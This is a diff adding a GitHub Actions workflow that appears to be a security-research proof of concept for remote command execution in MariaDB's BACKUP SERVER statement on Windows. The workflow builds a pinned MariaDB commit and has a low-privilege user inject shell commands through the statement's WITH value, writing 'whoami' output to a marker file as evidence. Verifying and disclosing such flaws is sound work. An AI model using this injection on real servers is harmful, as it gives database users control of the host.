@@ -1,0 +1,145 @@
+name: MariaDB BACKUP SERVER Windows E2E
+
+on:
+  push:
+    branches:
+      - security-research/mariadb-backup-rce-win-e2e
+  workflow_dispatch:
+
+permissions:
+  contents: read
+
+jobs:
+  windows-e2e:
+    name: Build pinned MariaDB source and verify marker execution
+    runs-on: windows-2025
+    timeout-minutes: 90
+
+    steps:
+      - name: Checkout harness branch
+        uses: actions/checkout@v6
+        with:
+          fetch-depth: 1
+
+      - name: Checkout pinned MariaDB source
+        uses: actions/checkout@v6
+        with:
+          repository: MariaDB/server
+          ref: 1ef842e9c38418755d751d963eda6b2fa56cf4b5
+          path: mariadb
+          fetch-depth: 1
+
+      - name: Configure Git for MariaDB Windows tests
+        shell: pwsh
+        run: |
+          git config --global core.autocrlf input
+          git -C mariadb config submodule.storage/columnstore/columnstore.update none
+          git -C mariadb config submodule.storage/maria/libmarias3.update none
+          git -C mariadb config submodule.storage/rocksdb/rocksdb.update none
+          git -C mariadb config submodule.wsrep-lib.update none
+
+      - name: Install WinFlexBison
+        id: bison
+        uses: MariaDB/server/.github/actions/winflexbison@1ef842e9c38418755d751d963eda6b2fa56cf4b5
+
+      - name: Build MariaDB (same CMake profile as upstream Windows CI)
+        shell: pwsh
+        run: |
+          Set-Location "$env:GITHUB_WORKSPACE\mariadb"
+          New-Item -ItemType Directory -Force -Path bld | Out-Null
+          Set-Location bld
+          cmake .. -DWITH_SSL=bundled `
+            -DPLUGIN_COLUMNSTORE=NO `
+            -DPLUGIN_CONNECT=NO `
+            -DPLUGIN_MROONGA=NO `
+            -DPLUGIN_OQGRAPH=NO `
+            -DPLUGIN_ROCKSDB=NO `
+            -DPLUGIN_SPIDER=NO `
+            -DPLUGIN_SPHINX=NO
+          if ($LASTEXITCODE -ne 0) { throw "CMake configure failed: $LASTEXITCODE" }
+          cmake --build . --config Debug --verbose -- -m
+          if ($LASTEXITCODE -ne 0) { throw "MariaDB build failed: $LASTEXITCODE" }
+
+      - name: Save WinFlexBison cache
+        uses: MariaDB/server/.github/actions/winflexbison-save@1ef842e9c38418755d751d963eda6b2fa56cf4b5
+        with:
+          key: ${{ steps.bison.outputs.key }}
+          fresh: ${{ steps.bison.outputs.fresh }}
+
+      - name: Run restricted-account BACKUP SERVER probe
+        shell: pwsh
+        run: |
+          $marker = Join-Path $env:TEMP 'maria-rce-proof.txt'
+          Remove-Item -LiteralPath $marker -Force -ErrorAction SilentlyContinue
+
+          $test = @'
+          --source include/have_innodb.inc
+          --disable_query_log
+          --disable_result_log
+          DROP USER IF EXISTS 'backup_rce'@'localhost';
+          CREATE USER 'backup_rce'@'localhost' IDENTIFIED BY 'marker-pass';
+          GRANT RELOAD, SELECT ON *.* TO 'backup_rce'@'localhost';
+          --connect probe,localhost,backup_rce,marker-pass,test
+          BACKUP SERVER WITH 'no-helper&pushd %TEMP%&whoami>maria-rce-proof.txt&popd&more>NUL&rem' OPTIONS CONCURRENT=1;
+          --disconnect probe
+          --connection default
+          DROP USER 'backup_rce'@'localhost';
+          --enable_result_log
+          --enable_query_log
+          '@
+
+          $sourceSuite = Join-Path $env:GITHUB_WORKSPACE 'mariadb\mysql-test\suite\backup'
+          $buildSuite = Join-Path $env:GITHUB_WORKSPACE 'mariadb\bld\mysql-test\suite\backup'
+          $written = $false
+          foreach ($dir in @($sourceSuite, $buildSuite)) {
+            if (Test-Path -LiteralPath $dir) {
+              [System.IO.File]::WriteAllText((Join-Path $dir 'backup_win_rce_marker.test'), $test)
+              [System.IO.File]::WriteAllText((Join-Path $dir 'backup_win_rce_marker.result'), '')
+              $written = $true
+            }
+          }
+          if (-not $written) { throw 'Could not locate MariaDB MTR backup suite directory.' }
+
+          $env:PATH = "C:\Strawberry\perl\bin;$env:PATH;C:\Program Files (x86)\Windows Kits\10\Debuggers\x64"
+          Set-Location "$env:GITHUB_WORKSPACE\mariadb"
+          perl bld\mysql-test\mysql-test-run.pl --parallel=1 --suite=backup backup_win_rce_marker
+          if ($LASTEXITCODE -ne 0) { throw "MTR probe failed: $LASTEXITCODE" }
+
+      - name: Verify the OS identity marker
+        shell: pwsh
+        run: |
+          $marker = Join-Path $env:TEMP 'maria-rce-proof.txt'
+          if (-not (Test-Path -LiteralPath $marker)) {
+            throw "No marker file found at $marker; no RCE proof."
+          }
+
+          $identity = (Get-Content -LiteralPath $marker -Raw).Trim()
+          if ([string]::IsNullOrWhiteSpace($identity)) {
+            throw 'Marker file exists but contains no OS identity.'
+          }
+
+          $evidence = Join-Path $env:TEMP 'mariadb-backup-rce-evidence.txt'
+          @(
+            'result=PASS'
+            'source_repository=MariaDB/server'
+            'source_commit=1ef842e9c38418755d751d963eda6b2fa56cf4b5'
+            'platform=windows-2025'
+            'sql_privileges=global RELOAD, SELECT only'
+            "marker_path=$marker"
+            "server_process_identity=$identity"
+          ) | Set-Content -LiteralPath $evidence
+
+          Get-Content -LiteralPath $evidence
+          "## MariaDB BACKUP SERVER Windows E2E" | Out-File -FilePath $env:GITHUB_STEP_SUMMARY -Append
+          Get-Content -LiteralPath $evidence | Out-File -FilePath $env:GITHUB_STEP_SUMMARY -Append
+
+      - name: Upload E2E evidence
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: mariadb-backup-rce-windows-e2e
+          path: |
+            ${{ runner.temp }}\maria-rce-proof.txt
+            ${{ runner.temp }}\mariadb-backup-rce-evidence.txt
+          if-no-files-found: warn
+          retention-days: 7
